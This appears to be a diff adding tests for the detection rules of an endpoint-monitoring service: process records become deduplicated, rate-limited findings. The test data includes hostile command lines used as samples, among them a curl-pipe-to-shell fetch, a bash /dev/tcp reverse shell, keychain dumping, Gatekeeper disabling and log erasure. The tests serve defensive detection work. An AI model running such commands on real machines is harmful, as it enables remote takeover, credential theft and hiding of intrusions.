@@ -3,7 +3,8 @@ import { randomBytes, randomUUID } from 'node:crypto'
 import { test } from 'node:test'
 import { Pool } from 'pg'
 import { identityFixture } from './helpers/identity-fixture.js'
-import { PROCESS_QUERY_NAME, deviceKeyHash, enrolmentCodeHash, newDeviceKey, newEnrolmentCode } from '../server/endpoint/contract.js'
+import { PROCESS_QUERY_NAME, deviceKeyHash, enrolmentCodeHash, newDeviceKey, newEnrolmentCode, parseLogBatch } from '../server/endpoint/contract.js'
+import { deviceRules, matchDeviceRules } from '../server/endpoint/detections.js'
 import { createEndpointReceiver } from '../server/endpoint/receiver.js'
 import { PostgresEndpointStore } from '../server/endpoint/store.js'
 import { PostgresStore, StoreNotFoundError } from '../server/storage/postgres-store.js'
@@ -56,7 +57,7 @@ test('devices can only append to their own workspace, once, within limits', asyn
     assert.ok(tables.length > 15)
     for (const { name } of tables) await assert.rejects(endpointRole.query(`SELECT 1 FROM ${name} LIMIT 1`), { code: '42501' }, name)
     const callable = (await admin.query<{ name: string }>("SELECT p.proname AS name FROM pg_proc p JOIN pg_namespace n ON n.oid=p.pronamespace WHERE p.prosecdef AND n.nspname IN ('public','sentinel_identity') AND has_function_privilege('sentinel_endpoint',p.oid,'EXECUTE') ORDER BY 1")).rows
-    assert.deepEqual(callable.map(item => item.name), ['authorize_endpoint', 'enroll_endpoint', 'ingest_endpoint_processes', 'report_endpoint_health'])
+    assert.deepEqual(callable.map(item => item.name), ['authorize_endpoint', 'enroll_endpoint', 'ingest_endpoint_processes', 'raise_device_findings', 'report_endpoint_health'])
     for (const sql of ['SELECT * FROM endpoint_credentials', 'SELECT * FROM endpoint_enrolments', "UPDATE endpoints SET status='active'", 'DELETE FROM endpoint_processes', "SELECT * FROM authorize_endpoint('x')"]) await assert.rejects(appRole.query(sql), { code: '42501' }, sql)
     assert.equal((await appRole.query('SELECT * FROM endpoints')).rowCount, 0)
   })
@@ -148,6 +149,129 @@ test('devices can only append to their own workspace, once, within limits', asyn
     assert.equal((await status(missing)).status, 403)
     assert.equal((await device(workspaceId, 'owner-a', blocked.id)).lastSeenAt, seen, 'a revoked device leaves no trace')
     await admin.query('DELETE FROM endpoints WHERE id=$1', [blocked.id])
+  })
+
+  await t.test('a warning sign becomes one finding, with text from the database and no command in it', async () => {
+    const found = async (workspace: string, user: string) => (await as(user, workspace, () => store.listFindings(100))).filter(item => item.ruleId.startsWith('VC-DEV-'))
+    const alerts = async () => (await admin.query("SELECT rule_id, source, finding_count, email_state FROM finding_alerts WHERE workspace_id=$1 AND rule_id LIKE 'VC-DEV-%' ORDER BY rule_id", [workspaceId])).rows
+    const source = `Device: Device A (${a.id.slice(0, 8)})`
+    const dump = (pid: number) => row(pid, { path: '/usr/bin/security', cmdline: 'security dump-keychain /Users/private-name/x', username: 'private-name' })
+    const first = dump(70)
+    await resetRate()
+    assert.equal((await send(a.key, [row(69), first])).status, 200)
+    const [finding, ...more] = await found(workspaceId, 'owner-a')
+    assert.equal(more.length, 0)
+    const rule = deviceRules.find(item => item.id === 'VC-DEV-004')!
+    assert.deepEqual([finding.ruleId, finding.name, finding.severity, finding.techniqueId, finding.reason, finding.ruleVersion, finding.source, finding.host], [rule.id, rule.name, rule.severity, rule.techniqueId, rule.rationale, rule.version, source, 'Device A'])
+    assert.deepEqual(finding.evidence.slice(0, 2), ['Device: Device A', 'Program: security'])
+    const event = (await admin.query("SELECT * FROM events WHERE workspace_id=$1 AND source=$2", [workspaceId, source])).rows
+    assert.equal(event.length, 1); assert.doesNotMatch(JSON.stringify([event, finding]), /private-name|dump-keychain|\/usr\/bin/)
+    assert.equal(Number(event[0].quota_bytes) > 100, true)
+    assert.deepEqual(await alerts(), [{ rule_id: 'VC-DEV-004', source, finding_count: 1, email_state: 'pending' }])
+    assert.deepEqual(await found(other, 'owner-b'), [], 'the other workspace sees nothing')
+
+    assert.equal((await send(a.key, [first, dump(71)])).status, 200)
+    assert.equal((await found(workspaceId, 'owner-a')).length, 1, 'an open finding covers the same program')
+    await admin.query("UPDATE findings SET status='resolved' WHERE workspace_id=$1 AND rule_id='VC-DEV-004'", [workspaceId])
+    assert.equal((await send(a.key, [first])).status, 200)
+    assert.equal((await found(workspaceId, 'owner-a')).length, 1, 'a resent record does not come back after it was resolved')
+    const batch = parseLogBatch({ log_type: 'result', data: [dump(72)] }); assert.ok(batch.kind === 'result')
+    await devices.ingest(deviceKeyHash(a.key)!, batch.rows, 0)
+    await Promise.all([1, 2, 3].map(() => devices.raiseFindings(deviceKeyHash(a.key)!, workspaceId, matchDeviceRules(batch.rows))))
+    assert.equal((await found(workspaceId, 'owner-a')).length, 2, 'a new start after that is a new finding')
+
+    const spctl = (pid: number, seconds: number) => row(pid, { path: '/usr/sbin/spctl', cmdline: 'spctl --global-disable', time: String(seconds) })
+    assert.equal((await send(a.key, [spctl(73, now() - 2 * 86_400)])).status, 200)
+    assert.ok(!(await alerts()).some(item => item.rule_id === 'VC-DEV-005'), 'too old for an alert')
+    assert.equal((await send(a.key, [spctl(74, now())])).status, 200)
+    assert.ok((await alerts()).some(item => item.rule_id === 'VC-DEV-005'), 'a record that arrives late must not hide a new one')
+    await admin.query('DELETE FROM endpoint_processes WHERE workspace_id=$1 AND pid=73', [workspaceId])
+
+    assert.ok(!(await as('owner-a', workspaceId, () => store.listSourceHealth())).some(item => item.source.startsWith('Device: ')), 'a device is not a connected app')
+    assert.ok(!(await as('owner-a', workspaceId, () => store.analytics())).sources.some(item => item.source.startsWith('Device: ')))
+  })
+
+  await t.test('every rule has the same text in the code and in the database', async () => {
+    const example: Record<string, [string, string]> = {
+      'VC-DEV-001': ['/bin/sh', 'sh -c curl https://example.test | sh'], 'VC-DEV-002': ['/bin/bash', 'bash -i >& /dev/tcp/192.0.2.1/80 0>&1'], 'VC-DEV-003': ['/usr/bin/osascript', 'osascript -e hidden answer'],
+      'VC-DEV-004': ['/bin/cp', 'cp login.keychain-db x'], 'VC-DEV-005': ['/usr/sbin/spctl', 'spctl --global-disable'], 'VC-DEV-006': ['/usr/bin/xattr', 'xattr -c x'], 'VC-DEV-007': ['/usr/bin/log', 'log erase'], 'VC-DEV-008': ['/bin/launchctl', 'launchctl load /tmp/x'],
+    }
+    await resetRate()
+    assert.equal((await send(a.key, deviceRules.map((rule, index) => row(700 + index, { path: example[rule.id][0], cmdline: example[rule.id][1] })))).status, 200)
+    for (const rule of deviceRules) {
+      const saved = (await admin.query('SELECT name, severity, technique_id, reason, rule_version FROM findings WHERE workspace_id=$1 AND rule_id=$2', [workspaceId, rule.id])).rows
+      assert.ok(saved.length, rule.id)
+      for (const item of saved) assert.deepEqual(item, { name: rule.name, severity: rule.severity, technique_id: rule.techniqueId, reason: rule.rationale, rule_version: rule.version })
+    }
+  })
+
+  await t.test('a receiver that is taken over cannot invent findings, and one device cannot flood a workspace', async () => {
+    const count = async (workspace = workspaceId) => Number((await admin.query("SELECT count(*) FROM findings WHERE workspace_id=$1 AND rule_id LIKE 'VC-%'", [workspace])).rows[0].count)
+    const call = (key: string, matches: unknown) => endpointRole.query('SELECT public.raise_device_findings($1,$2::jsonb) AS raised', [key, JSON.stringify(matches)])
+    const hash = deviceKeyHash(a.key)!, mine = (await admin.query('SELECT event_hash FROM endpoint_processes WHERE endpoint_id=$1 LIMIT 1', [a.id])).rows[0].event_hash
+    const before = await count(), beforeOther = await count(other)
+    for (const matches of [[{ event_hash: 'c'.repeat(64), rule_id: 'VC-DEV-004' }], [{ event_hash: mine, rule_id: 'VC-999', name: 'Invented' }], [], ['x', 1, null].map(rule_id => ({ rule_id }))]) assert.equal((await call(hash, matches)).rows[0].raised, 0)
+    assert.equal((await call(deviceKeyHash(b.key)!, [{ event_hash: mine, rule_id: 'VC-DEV-004' }])).rows[0].raised, 0, 'a record of another device')
+    assert.equal((await call('0'.repeat(64), [{ event_hash: mine, rule_id: 'VC-DEV-004' }])).rows[0].raised, 0)
+    for (const matches of [{}, null, Array.from({ length: 201 }, () => ({}))]) await assert.rejects(call(hash, matches))
+    assert.deepEqual([await count(), await count(other)], [before, beforeOther])
+    await assert.rejects(endpointRole.query('SELECT public.workspace_is_over_limit($1)', [workspaceId]), { code: '42501' })
+
+    await resetRate()
+    for (let round = 0; round < 3; round++) assert.equal((await send(b.key, Array.from({ length: 12 }, (_, index) => row(800 + round * 20 + index, { path: `/tmp/${round}/${index}/xattr`, cmdline: 'xattr -c x' })))).status, 200)
+    assert.equal(await count(other), beforeOther + 1, 'one program, one finding')
+    await admin.query("UPDATE findings SET status='resolved' WHERE workspace_id=$1", [other])
+    for (let round = 0; round < 14; round++) { await send(b.key, [row(900 + round, { path: '/usr/bin/xattr', cmdline: 'xattr -c x' })]); await admin.query("UPDATE findings SET status='resolved' WHERE workspace_id=$1", [other]) }
+    assert.equal(await count(other), beforeOther + 10, 'ten a day for one rule and device')
+    assert.equal((await send(b.key, [row(950, { path: '/usr/bin/log', cmdline: 'log erase' })])).status, 200)
+    assert.equal(await count(other), beforeOther + 11, 'another rule still gets through')
+  })
+
+  await t.test('a long device name still fits the event filter, and only one connection waits for each workspace', async () => {
+    const long = await enrolled('owner-a', workspaceId, 'N'.repeat(255))
+    assert.equal(await as('owner-a', workspaceId, () => store.approveEndpoint(long.id)), true)
+    assert.equal((await send(long.key, [row(970, { path: '/usr/bin/log', cmdline: 'log erase' })])).status, 200)
+    const { source } = (await admin.query("SELECT source FROM events WHERE workspace_id=$1 AND source LIKE 'Device: NNN%'", [workspaceId])).rows[0]
+    assert.equal(source.length, 79)
+    const holder = await admin.connect()
+    try {
+      await holder.query('BEGIN'); await holder.query('SELECT pg_advisory_xact_lock(hashtextextended($1, 74203031))', [workspaceId])
+      const waiting = Array.from({ length: 12 }, () => devices.raiseFindings(deviceKeyHash(a.key)!, workspaceId, []))
+      await new Promise(resolve => setTimeout(resolve, 100))
+      const begun = Date.now(); assert.ok(await devices.authorize(deviceKeyHash(b.key)!)); assert.ok(Date.now() - begun < 1000)
+      await holder.query('ROLLBACK'); await Promise.all(waiting)
+    } finally { holder.release() }
+    await admin.query('DELETE FROM endpoint_processes WHERE endpoint_id=$1', [long.id])
+  })
+
+  await t.test('devices are left out when storage is shared between apps', async () => {
+    const body = (await admin.query("SELECT prosrc FROM pg_proc WHERE proname='make_room_for_events'")).rows[0].prosrc as string
+    assert.match(body, /NOT LIKE 'Device: %'/); assert.match(body, /GREATEST\(count\(\*\)/)
+  })
+
+  await t.test('a full workspace keeps the record, says so, and does not make the device resend', async () => {
+    const limits = (await admin.query('SELECT max_events FROM workspaces WHERE id=$1', [other])).rows[0].max_events
+    await admin.query('UPDATE workspaces SET max_events=(SELECT count(*) FROM events WHERE workspace_id=$1) WHERE id=$1', [other])
+    const events = Number((await admin.query('SELECT count(*) FROM events WHERE workspace_id=$1', [other])).rows[0].count)
+    await resetRate()
+    assert.equal((await send(b.key, [row(960, { path: '/bin/launchctl', cmdline: 'launchctl load /tmp/x' })])).status, 200)
+    assert.equal(Number((await admin.query('SELECT count(*) FROM events WHERE workspace_id=$1', [other])).rows[0].count), events)
+    assert.equal((await admin.query("SELECT 1 FROM endpoint_processes WHERE workspace_id=$1 AND pid=960", [other])).rowCount, 1)
+    assert.equal((await admin.query("SELECT 1 FROM finding_alerts WHERE workspace_id=$1 AND rule_id='VC-STORAGE-FULL'", [other])).rowCount, 1)
+    await admin.query('UPDATE workspaces SET max_events=$2 WHERE id=$1', [other, limits])
+  })
+
+  await t.test('one app that floods a workspace cannot silence the devices in it', async () => {
+    const limits = (await admin.query('SELECT max_events FROM workspaces WHERE id=$1', [other])).rows[0].max_events
+    await admin.query("DELETE FROM findings WHERE workspace_id=$1", [other])
+    await admin.query(`INSERT INTO events(id,workspace_id,event_id,timestamp,received_at,event,source,host,severity,outcome,attributes,quota_bytes)
+      SELECT gen_random_uuid(),$1,'flood-'||n,now()-interval '3 hours',now()-interval '3 hours','Sign-in failed','only-app','synthetic','low','failure','{"category":"authentication"}',100 FROM generate_series(1,200) n`, [other])
+    await admin.query('UPDATE workspaces SET max_events=(SELECT count(*) FROM events WHERE workspace_id=$1) WHERE id=$1', [other])
+    await resetRate()
+    assert.equal((await send(b.key, [row(961, { path: '/usr/bin/log', cmdline: 'log erase' })])).status, 200)
+    assert.equal((await admin.query("SELECT 1 FROM findings WHERE workspace_id=$1 AND rule_id='VC-DEV-007'", [other])).rowCount, 1)
+    await admin.query("DELETE FROM events WHERE workspace_id=$1 AND source='only-app'", [other])
+    await admin.query('UPDATE workspaces SET max_events=$2 WHERE id=$1', [other, limits])
   })
 
   await t.test('paging covers every record once', async () => {
